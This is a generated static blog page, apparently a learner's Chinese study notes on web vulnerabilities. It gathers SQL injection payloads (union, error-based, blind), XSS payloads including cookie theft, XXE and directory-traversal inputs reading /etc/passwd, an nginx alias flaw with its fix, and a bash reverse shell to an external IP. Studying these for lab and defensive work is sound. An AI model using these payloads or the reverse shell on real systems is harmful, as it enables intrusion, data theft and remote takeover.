@@ -1,0 +1,881 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>
+        常规漏洞 - 我的静态博客
+    </title>
+    <!-- 引入hightlight.js和CSS样式 -->
+    <link rel="stylesheet" href="/static/css/atom-one-dark.css">
+    <script src="/static/js/highlight.js"></script>
+    <!-- 添加网站图标 icon -->
+    <link rel="icon" type="image/png" href="/static/favicon.png" sizes="192x192">
+    <!-- 导入文章页面样式 -->
+    <link rel="stylesheet" href="/static/css/post.css">
+    <!-- 导入返回顶部按钮样式 -->
+    <link rel="stylesheet" href="/static/css/back-to-top.css">
+    <!-- 导入其他样式 -->
+    <link rel="stylesheet" href="/static/css/other.css">
+    <!-- 导入全局样式 -->
+    <link rel="stylesheet" href="/static/css/global.css">
+    <!-- 导入搜索框前端js文件 -->
+    <script src="/static/js/search-client.js"></script>
+    <script src="/static/js/back-to-top.js"></script>
+
+    <style>
+        /* 📌 步骤 1: 定义本地可变字体 */
+        @font-face {
+            /* 设定一个清晰的本地字体名称 */
+            font-family: 'Noto Sans SC VF';
+            /* 定义此可变字体支持的字重范围（通常是 100 到 900） */
+            font-weight: 100 900;
+            font-style: normal;
+            /* 引用本地文件路径，确保路径正确 */
+            src: url('/static/fonts/NotoSansSC-VariableFont_wght.woff2') format('woff2-variations');
+        }
+
+        a {
+            /* color: var(--primary-color); */
+            text-decoration: none;
+            transition: color 0.2s ease-in-out;
+        }
+
+        /* 鼠标移到文章标题显示下划线，不好看，去掉 */
+        /* .page-container a:hover {
+            color: #1d4ed8;
+            text-decoration: underline;
+        } */
+
+
+        /* --- 页面主体布局 --- */
+        .page-container {
+            display: flex;
+            max-width: 1400px;
+            margin: 18px auto;
+            /*改变与顶部导航栏的间距*/
+            padding: 0 20px;
+            gap: 40px;
+            align-items: flex-start;
+            position: relative;
+        }
+
+        /* 【美化 3】卡片阴影和交互优化 */
+        .main-content {
+            flex: 1;
+            min-width: 0;
+            background: var(--card-bg);
+            padding: 40px;
+            box-shadow: 0 4px 6px -1px rgba(0, 0, 0, 0.05), 0 2px 4px -1px rgba(0, 0, 0, 0.03);
+            border-radius: 16px;
+            transition: transform 0.3s ease, box-shadow 0.3s ease;
+        }
+
+        /* 【TOC 容器占位符】 */
+        .sidebar {
+            width: var(--sidebar-width);
+            flex-shrink: 0;
+        }
+
+        /* --- 目录样式：固定定位 + 内部滚动 --- */
+
+        /* 1. 目录卡片：固定定位到视口右侧 */
+        .toc-container {
+            background: var(--card-bg);
+            padding: 20px;
+            border-radius: 12px;
+            box-shadow: 0 4px 6px -1px rgba(0, 0, 0, 0.05);
+            transition: all 0.3s;
+
+            /* 核心修复：固定定位到右侧视口 */
+            /* 避开 Header */
+            position: fixed;
+            top: 90px;
+            /* 计算容器居中后，TOC 应该在的位置 */
+            bottom: 10px;
+            /*TOC往右边移动一点，减了20px*/
+            right: calc((100vw - 1200px) / 2 - 120px);
+            width: var(--sidebar-width);
+            z-index: 90;
+            /* 限制最大高度，防止目录列表过长超出视口 */
+            /* 100vh - 顶部间距(100px) - 底部间距(20px) */
+            max-height: calc(100vh - 120px);
+
+
+            /* 允许卡片内内容滚动 */
+            overflow: hidden;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* 2. 目录列表：添加滚动条 */
+        #toc {
+            flex-grow: 1;
+            overflow-y: auto;
+            /* 核心：让目录列表内部出现滚动条 */
+            padding-right: 15px;
+            /* 防止滚动条覆盖文本 */
+        }
+
+        .toc-title {
+            margin-top: 0;
+            font-size: 1.1rem;
+            color: #111827;
+            font-weight: 700;
+            margin-bottom: 15px;
+            flex-shrink: 0;
+        }
+
+        .toc-list,
+        .toc-list ul {
+            list-style: none;
+            padding: 0;
+            margin: 0;
+        }
+
+        .toc-item {
+            margin-bottom: 8px;
+        }
+
+        .toc-link {
+            color: #4b5563;
+            text-decoration: none;
+            display: block;
+            padding: 4px 0;
+            font-size: 0.95rem;
+            border-left: 2px solid transparent;
+            padding-left: 10px;
+            margin-left: -12px;
+        }
+
+        .toc-level-2 {
+            padding-left: 10px;
+            font-weight: 500;
+        }
+
+        .toc-level-3 {
+            padding-left: 25px;
+            font-size: 0.9rem;
+        }
+
+        .toc-level-4 {
+            /* 【缩进】比 toc-level-3 (25px) 增加 15px 左右 */
+            padding-left: 40px;
+            /* 【字号】比 toc-level-3 (0.9rem) 略小，或保持一致 */
+            font-size: 0.85rem;
+            /* 【字重】使用 normal (400) 或更轻 */
+            font-weight: normal;
+            /* 或 400 */
+        }
+
+        /* 确保激活状态样式应用到 #toc 内的所有 a 标签 */
+        .toc-container a.active {
+            /* 1. 文字颜色改为 白色 */
+            color: #ffffff !important;
+            font-weight: 700;
+            border-left-color: #00c4b6 !important;
+            background-color: #00c4b6;
+            /* 设置圆角样式 */
+            border-radius: 8px;
+        }
+
+        /* 并且原有的非激活状态样式也要作用于所有 a 标签 */
+        .toc-link,
+        #toc a {
+            /* 确保这里包含所有 a 标签 */
+            color: #4b5563;
+            text-decoration: none;
+            display: block;
+            padding: 4px 0;
+            font-size: 0.95rem;
+            border-left: 2px solid transparent;
+            padding-left: 10px;
+            margin-left: -12px;
+        }
+
+        /* 升级后的鼠标悬停样式，确保优先级足够高 */
+        .toc-link:hover,
+        #toc a:hover {
+            color: var(--primary-color);
+            border-left-color: var(--primary-color);
+        }
+
+
+        /* --- 文章内容样式 (保持不变) --- */
+        .post-title {
+            margin-top: 0;
+            font-size: 2.25rem;
+            color: #111827;
+            letter-spacing: -0.025em;
+            font-weight: 800;
+        }
+
+        /* 【美化 6】行内代码块样式 */
+        .article-content code:not(.hljs) {
+            background-color: var(--inline-code-bg);
+            color: var(--inline-code-color);
+            padding: 2px 6px;
+            margin: 0 2px;
+            border-radius: 4px;
+            font-family: 'SFMono-Regular', Consolas, 'Liberation Mono', Menlo, monospace;
+            font-size: 0.95em;
+            white-space: nowrap;
+        }
+
+        /* --- Mac 风格代码块样式 (保持不变) --- */
+        .mac-code-block {
+            background: var(--mac-bg-body);
+            border-radius: 10px;
+            box-shadow: 0 20px 25px -5px rgba(0, 0, 0, 0.1), 0 10px 10px -5px rgba(0, 0, 0, 0.04);
+            margin: 2.5em 0;
+            overflow: hidden;
+            position: relative;
+        }
+
+        .mac-code-header {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            background: var(--mac-bg-header);
+            /* 代码块顶部的深色标题栏，缩小高度，将上下 padding 从 12px 减少到 8px，左右保持 18px */
+            padding: 1px 12px;
+            /*最终改为1px 12px 比较好*/
+            border-bottom: 1px solid var(--mac-border);
+            font-family: sans-serif;
+            user-select: none;
+            cursor: pointer;
+        }
+
+        .mac-header-left {
+            display: flex;
+            align-items: center;
+            gap: 15px;
+        }
+
+        .mac-dots {
+            display: flex;
+            gap: 8px;
+        }
+
+        .mac-dot {
+            width: 12px;
+            height: 12px;
+            border-radius: 50%;
+        }
+
+        .mac-dot.red {
+            background: #ff5f56;
+            border: 1px solid #e0443e;
+        }
+
+        .mac-dot.yellow {
+            background: #ffbd2e;
+            border: 1px solid #dea123;
+        }
+
+        .mac-dot.green {
+            background: #27c93f;
+            border: 1px solid #1aab29;
+        }
+
+        .lang-label {
+            color: var(--mac-text-muted);
+            font-size: 0.85rem;
+            font-weight: 600;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+
+        .mac-header-actions {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .mac-icon-btn {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            width: 30px;
+            height: 30px;
+            padding: 5px;
+            background: transparent;
+            color: var(--mac-text-muted);
+            border: none;
+            border-radius: 6px;
+            cursor: pointer;
+            transition: all 0.2s;
+            flex-shrink: 0;
+        }
+
+        .mac-icon-btn:hover {
+            background: var(--mac-btn-hover);
+            color: #fff;
+        }
+
+        .mac-icon-btn.copied {
+            color: #34d399;
+        }
+
+        .toggle-btn svg {
+            transition: transform 0.3s ease;
+        }
+
+        .mac-code-block.collapsed .toggle-btn svg {
+            transform: rotate(180deg);
+        }
+
+        .mac-code-body {
+            max-height: 2000px;
+            opacity: 1;
+            transition: all 0.3s ease-in-out;
+            overflow: hidden;
+        }
+
+        .mac-code-block.collapsed .mac-code-body {
+            max-height: 0;
+            opacity: 0;
+            padding: 0;
+        }
+
+        .article-content pre {
+            background: transparent !important;
+            margin: 0 !important;
+            border-radius: 0 !important;
+            padding: 0 !important;
+            display: flex;
+        }
+
+        .article-content pre code.hljs {
+            padding: 20px;
+            overflow-x: auto;
+            font-family: 'SFMono-Regular', Consolas, 'Liberation Mono', Menlo, monospace;
+            font-size: 0.95em;
+            line-height: 1.6;
+            background: transparent;
+            min-width: 0;
+        }
+
+        @media (max-width: 1240px) {
+
+            /* 当视口小于最大宽度时，调整 fixed 元素的 right 属性 */
+            .toc-container {
+                right: 20px;
+                /* 距离视口右侧 20px 间距 */
+            }
+        }
+
+        @media (max-width: 900px) {
+
+            /* 移动端恢复正常流 */
+            .page-container {
+                flex-direction: column;
+                gap: 30px;
+            }
+
+            .sidebar {
+                width: 100%;
+            }
+
+            .toc-container {
+                position: static;
+                top: auto;
+                right: auto;
+                width: 100%;
+                max-height: none;
+                overflow: visible;
+            }
+
+            #toc {
+                overflow-y: visible;
+                padding-right: 0;
+            }
+
+            .main-content {
+                padding: 25px;
+            }
+        }
+    </style>
+</head>
+
+<body>
+
+    <header class="header">
+        <div class="header-content">
+            <h1 class="site-title"><a href="/index.html">
+                    我的静态博客
+                </a></h1>
+
+            <div class="search-wrapper">
+                <input type="text" id="searchInput" class="search-input" placeholder="搜索文章...">
+                <div id="searchResults" class="search-results-dropdown"></div>
+            </div>
+
+            <nav class="nav-links">
+                <a href="/index.html">首页</a>
+                <a href="/categories.html">分类</a>
+                <a href="/archives.html">归档</a>
+            </nav>
+        </div>
+    </header>
+
+    <div class="page-container">
+
+        <main class="main-content">
+            <h1 class="post-title">
+                常规漏洞
+            </h1>
+
+            <div class="article-meta">
+                <span>📅 发布于 2025年3月1日</span>
+                <span style="margin-left: 15px;">📂 分类: web安全</span>
+            </div>
+
+            <article class="article-content">
+                <h1 id="sql-注入" tabindex="-1"><a class="header-anchor" href="#sql-注入"><span>sql 注入</span></a></h1>
+<h2 id="mysql" tabindex="-1"><a class="header-anchor" href="#mysql"><span>mysql</span></a></h2>
+<p>information_schema 数据库：用于存储数据库（元数据），例如数据库名、表名、列的数据类型、访问权限等。</p>
+<ul>
+<li>schemata 表存放了所有数据库的名字</li>
+<li>tables 表存放了数据库中的所有表名</li>
+<li>columns 表存放了数据库中所有列名</li>
+</ul>
+<p>在进行 sql 注入时，主要是对这三个进行操作。常规顺序：爆库名--爆表名--爆列名--拖数据</p>
+<p>判断数字型还是字符型注入</p>
+<pre><code>id=1 &amp;&amp; (select count(*) from (select distinct table_schema from information_schema.columns where table_schema!='information_schema' &amp;&amp;table_schema!='performance_schema'&amp;&amp;table_schema!='mysql')a)=1
+</code></pre>
+<pre><code class="language-SQL">select concat(table_name) from information_schema.tables where table_schema='dvwa' limit 0,1
+
+爆库名
+?id=-1' union select 1,database(),3 --+
+
+爆表名
+?id=-1' union select 1,2,group_concat(table_name) from information_schema.tables where table_schema=database()
+
+爆字段名
+?id=0' union select 1,2,group_concat(column_name) from information_schema.columns where table_schema=database() and table_name='fl4g'--+
+
+</code></pre>
+<p>vulnerables</p>
+<p>函数</p>
+<pre><code>group_concat
+concat
+</code></pre>
+<p>报错注入</p>
+<p>报错注入就是利用了数据库的某些机制，人为地制造错误条件，使得查询结果能够出现在错误信息中。</p>
+<p>updataxml()</p>
+<pre><code class="language-SQL">1' and updatexml(1,concat(0x7e,database(),0x7e,user()),1) --+
+</code></pre>
+<p>0x7e 是 ~ 符号，0x3a 是 : 符号</p>
+<p>extractvalue()</p>
+<pre><code class="language-SQL">1' and extractvalue(1,concat(0x7e,user(),0x7e,database())) --+
+</code></pre>
+<p>floor()</p>
+<pre><code class="language-SQL">1' union select count(*),concat(floor(rand(0)*2),database()) x from information_schema.schemata group by x --+
+</code></pre>
+<p>爆表名</p>
+<pre><code class="language-sql">
+1' union select count(*),concat(floor(rand(0)*2),database()) x from information_schema.schemata group by x --+
+
+1' union select count(*),concat(floor(rand(0)*2),0x3a,(select concat(table_name) from information_schema.tables where table_schema='dvwa' limit 0,1)) x from information_schema.schemata group by x#
+
+1' union select count(*),concat(floor(rand(0)*2),(select concat(table_name) from information_schema.tables where table_schema='dvwa' limit 0,1) x from information_schema.schemata group by x #
+</code></pre>
+<h2 id="布尔盲注" tabindex="-1"><a class="header-anchor" href="#布尔盲注"><span>布尔盲注</span></a></h2>
+<p>适用于页面没有回显字段，且 web 页面返回 True 或者 False。通过构造 SQL 语句，利用 and，or 等关键字来其后的语句 <code>true</code> 、 <code>false</code> 使 web 页面返回 true 或者 false，从而达到注入的目的来获取信息。</p>
+<p>获取数据库长度</p>
+<pre><code class="language-sql">Username = allen' and length(database())&gt;1 -- 
+</code></pre>
+<p>获得数据库的名字：截取字符串，转为 ASCII 编码</p>
+<pre><code class="language-sql">Username = allen' and ORD（mid(database(),1,1)）&gt;1
+</code></pre>
+<p>获取表的总数</p>
+<pre><code class="language-sql">Username = allen' and (select count(TABLE_NAME) from information_schema.TABLES where TABLE_SCHEMA = database() limit 0,1) =1 --+
+</code></pre>
+<p>获得表的长度</p>
+<pre><code class="language-sql">Username = allen' and (select length(TABLE_NAME) from information_schema.TABLES where TABLE_SCHEMA = database() limit 0,1) &gt;1 --
+</code></pre>
+<p>获得字段的总数</p>
+<pre><code class="language-sql">Username = allen11' or (select count(COLUMN_NAME) from information_schema.COLUMNS where TABLE_NAME = 0x16jinzhibiaomingzi) = 5 -- 
+</code></pre>
+<p>获得第一个字段的长度</p>
+<pre><code class="language-sql">Username = allen11' or (select length(COLUMN_NAME) from information_schema.COLUMNS where TABLE_NAME = 0x…..  Limit 0,1) = 2 -- 
+</code></pre>
+<p>获取的一个字段的名称</p>
+<pre><code class="language-sql">Username = allen11' or (select COLUMN_NAME from information_schema.COLUMNS where TABLE_NAME = 0x…..  Limit 0,1) = 'id' -- 
+</code></pre>
+<p>获取内容的长度：例如 username ，password</p>
+<pre><code class="language-sql">Username = allen11' or (select length(concat(username,&quot;-----&quot;,password)) form admin limit 0,1 )  = 16 -- 
+</code></pre>
+<p>获取内容：可以转 ACSII 编码</p>
+<pre><code class="language-sql">Username = allen11' or (select concat(username,&quot;-----&quot;,password) form admin limit 0,1 )  = 'mima' -- 
+</code></pre>
+<h2 id="时间盲注" tabindex="-1"><a class="header-anchor" href="#时间盲注"><span>时间盲注</span></a></h2>
+<p>时间盲注依靠 sleep () 函数，if () 函数</p>
+<p>例如：截取第一个字符串‘p’并转换为 ASCII 编码</p>
+<pre><code class="language-text">?id=1' and if(ascii(substr(database(),1,1))&gt;115,1,sleep(5)) --
+?id=1' and if((substr((select user()),1,1)=‘r’),sleep(5),1) --
+</code></pre>
+<p>获取数据库总数</p>
+<pre><code class="language-sql">id = 2 and sleep(IF( (select count( SCHEMA_NAME ) from information_schema.SCHEMATA )  &gt;1,5,1) )
+</code></pre>
+<p>获取表的表名</p>
+<pre><code class="language-sql"> if( (select ascii(substr(table_name,1,1) ) from information_schema.tables where table_schema = database() limit 0,1)&gt;0 ,sleep(5), sleep(20) )--
+</code></pre>
+<h2 id="宽字节注入" tabindex="-1"><a class="header-anchor" href="#宽字节注入"><span>宽字节注入</span></a></h2>
+<h1 id="xss-攻击" tabindex="-1"><a class="header-anchor" href="#xss-攻击"><span>XSS 攻击</span></a></h1>
+<p>常用 payload</p>
+<pre><code class="language-JavaScript">&lt;script&gt;alert(&quot;xss&quot;);&lt;/script&gt;
+&quot;&gt;&lt;script&gt;alert(&quot;xss&quot;);&lt;/script&gt;
+' onfocus=javascript:alert() '
+&quot;&gt; &lt;a href=javascript:alert(1)&gt;xxx&lt;/a&gt; &lt;&quot;
+大小写绕过
+双拼写绕过
+javascript:alert(document.cookie)
+利用href的隐藏属性自动Unicode解码，我们可以插入一段js伪协议
+&amp;#106;&amp;#97;&amp;#118;&amp;#97;&amp;#115;&amp;#99;&amp;#114;&amp;#105;&amp;#112;&amp;#116;&amp;#58;&amp;#97;&amp;#108;&amp;#101;&amp;#114;&amp;#116;&amp;#40;&amp;#41;
+</code></pre>
+<pre><code class="language-JavaScript">&lt;scirpt&gt;alert(&quot;xss&quot;);&lt;/script&gt;
+
+
+图片加载错误时触发
+&lt;img src=&quot;x&quot; onerror=alert(1)&gt;
+&lt;img src=&quot;1&quot; onerror=eval(&quot;alert('xss')&quot;)&gt;
+鼠标指针移动到元素时触发
+&lt;img src=1 onmouseover=&quot;alert(1)&quot;&gt;
+鼠标指针移出时触发
+&lt;img src=1 onmouseout=&quot;alert(1)&quot;&gt;
+
+
+
+
+&lt;a href=javascript:alert('xss')&gt;test&lt;/a&gt;
+&lt;a href=&quot;&quot; onmouseover=&quot;alert(/xss/)&quot;&gt;aa&lt;/a&gt;
+&lt;a href=&quot;&quot; onclick=alert('xss')&gt;a&lt;/a&gt;
+&lt;a href=&quot;&quot; onclick=eval(alert('xss'))&gt;aa&lt;/a&gt;
+&lt;a href=&quot;&quot; onmouseover=prompt('xss') y=2016&gt;aa&lt;/a&gt;
+
+
+
+&lt;svg onload=alert(1)&gt;
+
+</code></pre>
+<p>参考： <a href="https://blog.csdn.net/LYJ20010728/article/details/116462782">https://blog.csdn.net/LYJ20010728/article/details/116462782</a></p>
+<h1 id="文件包含漏洞" tabindex="-1"><a class="header-anchor" href="#文件包含漏洞"><span>文件包含漏洞</span></a></h1>
+<h1 id="xxe-漏洞" tabindex="-1"><a class="header-anchor" href="#xxe-漏洞"><span>XXE 漏洞</span></a></h1>
+<h2 id="简单介绍" tabindex="-1"><a class="header-anchor" href="#简单介绍"><span>简单介绍</span></a></h2>
+<p>XML 被设计为传输和存储数据，XML 文档结构包括 XML 声明、DTD 文档类型定义 (可选)、文档元素，其焦点是数据的内容，其把数据从 HTML 分离，是独立于软件和硬件的信息传输工具。<strong>XXE 漏洞全称 XMLExternal Entity Injection，即 xml 外部实体注入漏洞</strong>，XXE 漏洞发生在应用程序解析 XML 输入时，没有禁止外部实体的加载，导致<em>可加载恶意外部文件，造成文件读取、命令执行、内网端口扫描、攻击内网网站等危害</em>。</p>
+<p><em>要掌握 xxe 漏洞需要理解 xml 和 DTD 是什么东西</em>。参考： <a href="https://xz.aliyun.com/t/6887">https://xz.aliyun.com/t/6887</a> ，必看</p>
+<p>简单示例：一个简单的 payload，如果你看了上面的文章，就会明白这个 payload。简单地说，<code>1.txt</code> 替换了 test 的内容。<code>&amp;test</code> 这是固定的语法格式。参考： <a href="https://xz.aliyun.com/t/6887">https://xz.aliyun.com/t/6887</a> ，必看</p>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot; encoding=&quot;gb2312&quot;?&gt;
+&lt;!DOCTYPE a [
+	&lt;!ENTITY test SYSTEM &quot;D:/1.txt&quot;&gt;
+]&gt;
+&lt;a&gt;&amp;test;&lt;/a&gt;
+</code></pre>
+<p><img src="/static/images/web安全/images/image-20230628032759052.png" alt="" class="post-image"></p>
+<h2 id="漏洞利用" tabindex="-1"><a class="header-anchor" href="#漏洞利用"><span>漏洞利用</span></a></h2>
+<h3 id="有回显" tabindex="-1"><a class="header-anchor" href="#有回显"><span>有回显</span></a></h3>
+<p>1、文件读取</p>
+<p>bwapp-xxe 靶场，登录，low 级别，抓包。</p>
+<p><img src="/static/images/web安全/images/image-20230628065847392.png" alt="" class="post-image"></p>
+<p>插入 payload，读取文件。<code>&lt;!ENTITY bee SYSTEM &quot;/etc/passwd&quot;&gt;</code> 也可以。</p>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot; encoding=&quot;utf-8&quot;?&gt;
+&lt;!DOCTYPE reset [
+&lt;!ENTITY bee SYSTEM &quot;file:///etc/passwd&quot;&gt;
+]&gt;
+</code></pre>
+<p><img src="/static/images/web安全/images/image-20230628070106399.png" alt="" class="post-image"></p>
+<p>2、内网探测</p>
+<p>探测 80 端口，主机是否开启 80 端口。</p>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot; ?&gt;
+&lt;!DOCTYPE reset [
+&lt;!ENTITY bee SYSTEM &quot;http://192.168.78.134:80&quot;&gt;
+]&gt;
+</code></pre>
+<p>根据返回的报错内容，进行判断</p>
+<h3 id="无回显" tabindex="-1"><a class="header-anchor" href="#无回显"><span>无回显</span></a></h3>
+<h2 id="防御方法" tabindex="-1"><a class="header-anchor" href="#防御方法"><span>防御方法</span></a></h2>
+<p>禁止使用 DTD 的外部声明</p>
+<p>对用户提交过来的 XML 数据进行过滤。</p>
+<h1 id="目录穿越" tabindex="-1"><a class="header-anchor" href="#目录穿越"><span>目录穿越</span></a></h1>
+<p>1、简单介绍</p>
+<p>目录穿越（也被称为目录遍历）是通过使用 <code>../</code> 等<em><strong>目录控制序列或者文件的绝对路径</strong></em>来访问存储在文件系统上的任意文件和目录，特别是应用程序源代码、配置文件、重要的系统文件等。</p>
+<p><strong>路径穿越是网站被恶意人员利用，来得到其无权限访问的内容。通常是由于代码没有判断拼接路径的真实路径是否合法，最终导致文件读取。</strong></p>
+<p>一般来讲用户在网站进行浏览，所能见到的网页都是位于网站根目录下的文件，根目录以外的文件是不允许被未授权访问的。但是安全方面做得不严谨的 web 程序可能会出现目录穿越漏洞，恶意人员可以利用这个漏洞来读取根目录以外的文件夹。一旦成功，本不应该暴露的敏感信息就可能被泄漏给恶意人员。</p>
+<p>参考： <a href="https://blog.csdn.net/angry_program/article/details/107855078">https://blog.csdn.net/angry_program/article/details/107855078</a></p>
+<p>2、漏洞利用方式</p>
+<p>1）利用 <code>../</code> 返回上一级来遍历任意文件：<code>filename=../../../etc/passwd</code></p>
+<p>2）有时候可以直接采用绝对路径：<code>filename=/etc/passwd</code></p>
+<p>3）双写绕过：<code>filename=....//....//....///etc/passwd</code></p>
+<p>4）URL 编码绕过：可以双重编码试试。</p>
+<pre><code class="language-text">.   =&gt;  %2e
+/   =&gt;  %2f
+% =&gt; %25  (双重URL编码)
+</code></pre>
+<p>5）有些 web 会首先判断<strong>是否以一个固定的路径开头</strong>：<code>filename=/var/www/images/../../../etc/passwd</code></p>
+<p>6）截断文件后缀。某些 web 对 filename 的文件类型作了限制，只有当<strong>后缀为图片时</strong>才解析，<code>filename=../../../etc/passwd%00.jpg</code></p>
+<p>3、nginx 目录穿越漏洞</p>
+<p>原因：配置不当造成</p>
+<p>Nginx 是一个高性能的 HTTP 和反向代理服务器，经常被做为反向代理，动态的部分被 proxy_pass 传递给后端端口，而静态文件需要 Nginx 来处理。<em><strong>漏洞出现在服务器的静态文件中</strong></em>。如果静态文件存储在/home/目录下，而该目录在 url 中名字为 img，那么就需要用 alias 设置目录的别名。（img 是一个举例）</p>
+<p>Nginx 在配置别名 (Alias)的时候，如果忘记加/，将造成一个目录穿越漏洞</p>
+<p>例如：在如下配置中设置目录别名时，/img 配置为/tmp/的别名，那么当我们访问/img../时，nginx 实际处理的路径时/tmp/../，从而实现了穿越目录</p>
+<pre><code class="language-nginx">server {
+
+        listen       80;
+        server_name  _;
+        root         /var/www/html;
+        index        index.html index.htm;
+        autoindex on;
+
+        location /img {      # 后面没有 / 
+            alias /tmp/;
+        }
+    }
+</code></pre>
+<p><img src="/static/images/web安全/images/image-20230615213616330.png" alt="" class="post-image"></p>
+<p>修复漏洞只需在配置文件中，别名后加 <code>/ </code> 即可，如下</p>
+<pre><code class="language-nginx">server {
+
+        listen       80;
+        server_name  _;
+        root         /var/www/html;
+        index        index.html index.htm;
+        autoindex on;
+
+        location /img/ {   # 添加一个 / 
+            alias /tmp/;
+        }
+    }
+</code></pre>
+<p>CSRF 攻击</p>
+<p>为什么 token 可以预防 CSRF 攻击</p>
+<p>cookie 是浏览器在发起请求时默认添加的，在不小心访问恶意请求时，会自动添加 cookie，但是 token 需要用 js 来进行读取后（存储在local storage），添加到请求中。</p>
+<h1 id="ssrf" tabindex="-1"><a class="header-anchor" href="#ssrf"><span>ssrf</span></a></h1>
+<p>常使用的几种协议：</p>
+<ul>
+<li>http：探测内网主机存活、端口开放情况</li>
+<li>file：读取本地文件</li>
+<li>gopher：发送 GET 或 POST 请求；攻击内网应用，如 FastCGI、Redis</li>
+<li>dict：泄露安装软件版本信息，查看端口，操作内网 redis 访问等</li>
+</ul>
+<p>靶场搭建： <a href="https://github.com/Duoduo-chino/ssrf_vul">https://github.com/Duoduo-chino/ssrf_vul</a></p>
+<p>获取内网地址</p>
+<pre><code>url=file:///etc/hosts
+</code></pre>
+<p>判断：</p>
+<p>gopher 协议</p>
+<h2 id="反弹-shell-的几种方法" tabindex="-1"><a class="header-anchor" href="#反弹-shell-的几种方法"><span>反弹 shell 的几种方法</span></a></h2>
+<p>bash 反弹 shell</p>
+<p>kali 使用 nc 监听 4444 端口：<code>nc -lvvp 4444</code></p>
+<p>然后在目标主机执行以下命令</p>
+<pre><code class="language-shell"># 终端命令行执行
+bash -i &gt;&amp; /dev/tcp/8.140.21.107/4444 0&gt;&amp;1
+# 无终端执行
+bash -c &quot;bash -i &gt;&amp; /dev/tcp/8.140.21.107/4444 0&gt;&amp;1&quot;
+
+# 命令解释
+bash -c ：启动一个新的Bash Shell。-c表示后续参数是一个需要执行的命令字符串。
+bash -i ：启用交互模式（Interactive Shell），允许用户输入并保留Shell提示符
+&gt;&amp; ：将标准输出（stdout）和标准错误（stderr）合并，并重定向到指定位置。 
+/dev/tcp/8.140.21.107/4444 ：Bash的特殊语法（仅Bash支持），用于建立到此IP的端口的TCP连接。此处将输出发送到该连接。
+0&gt;&amp;1：整体效果是将标准输入也绑定到TCP连接，实现双向通信。
+`0&gt;`：表示重定向**标准输入（stdin）**。
+`&amp;1`：指向当前标准输出的位置（即上一步的TCP连接）。
+</code></pre>
+<p>nc</p>
+<pre><code class="language-shell">
+</code></pre>
+
+            </article>
+        </main>
+
+        
+            <aside class="sidebar">
+                <div class="toc-container">
+                    <h3 class="toc-title">文章目录</h3>
+                    <nav id="toc">
+                        <ul class="toc-list"><li class="toc-item toc-level-2"><a href="#mysql" class="toc-link">mysql</a></li><li class="toc-item toc-level-2"><a href="#布尔盲注" class="toc-link">布尔盲注</a></li><li class="toc-item toc-level-2"><a href="#时间盲注" class="toc-link">时间盲注</a></li><li class="toc-item toc-level-2"><a href="#宽字节注入" class="toc-link">宽字节注入</a></li><li class="toc-item toc-level-2"><a href="#简单介绍" class="toc-link">简单介绍</a></li><li class="toc-item toc-level-2"><a href="#漏洞利用" class="toc-link">漏洞利用</a></li><ul><li class="toc-item toc-level-3"><a href="#有回显" class="toc-link">有回显</a></li><li class="toc-item toc-level-3"><a href="#无回显" class="toc-link">无回显</a></li></ul><li class="toc-item toc-level-2"><a href="#防御方法" class="toc-link">防御方法</a></li><li class="toc-item toc-level-2"><a href="#反弹-shell-的几种方法" class="toc-link">反弹 shell 的几种方法</a></li></ul>
+                    </nav>
+                </div>
+            </aside>
+            
+
+    </div>
+
+    <button id="backToTop" class="back-to-top" aria-label="返回顶部">
+        <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor"
+            stroke-linecap="round" stroke-linejoin="round">
+            <polyline points="18 15 12 9 6 15"></polyline>
+        </svg>
+    </button>
+
+    <script>
+        document.addEventListener('DOMContentLoaded', () => {
+            // --- 1. 代码高亮 ---
+            hljs.highlightAll();
+
+            // --- 3. Mac 代码块构建逻辑 (保持不变) ---
+            const codeBlocks = document.querySelectorAll('.article-content pre');
+
+            codeBlocks.forEach(pre => {
+                const code = pre.querySelector('code');
+                if (!code || code.innerText.trim().length === 0) return;
+
+                // 获取语言
+                let language = 'CODE';
+                code.classList.forEach(cls => {
+                    if (cls.startsWith('language-') || (cls.startsWith('hljs') && cls !== 'hljs')) {
+                        language = cls.replace('language-', '').replace('hljs-', '').toUpperCase();
+                    }
+                });
+                const langMap = { 'JS': 'JAVASCRIPT', 'TS': 'TYPESCRIPT', 'PY': 'PYTHON', 'SH': 'BASH', 'YAML': 'YAML' };
+                if (langMap[language]) language = langMap[language];
+
+                // 创建容器
+                const macContainer = document.createElement('div');
+                macContainer.className = 'mac-code-block';
+
+                // 创建 Header
+                const headerElement = document.createElement('div');
+                headerElement.className = 'mac-code-header';
+
+                // Header 左侧
+                const headerLeft = document.createElement('div');
+                headerLeft.className = 'mac-header-left';
+                headerLeft.innerHTML = `
+                <div class="mac-dots">
+                    <div class="mac-dot red"></div>
+                    <div class="mac-dot yellow"></div>
+                    <div class="mac-dot green"></div>
+                </div>
+                <span class="lang-label">${language}</span>
+            `;
+
+                // Header 右侧
+                const headerActions = document.createElement('div');
+                headerActions.className = 'mac-header-actions';
+
+                // 复制按钮
+                const copyBtn = document.createElement('button');
+                copyBtn.className = 'mac-icon-btn copy-btn';
+                copyBtn.setAttribute('aria-label', '复制代码');
+                const copyIconSvg = '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round"><rect x="9" y="9" width="13" height="13" rx="2" ry="2"></rect><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"></path></svg>';
+                const successIconSvg = '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"></polyline></svg>';
+                copyBtn.innerHTML = copyIconSvg;
+
+                copyBtn.addEventListener('click', (e) => {
+                    e.stopPropagation();
+                    const textToCopy = code.innerText;
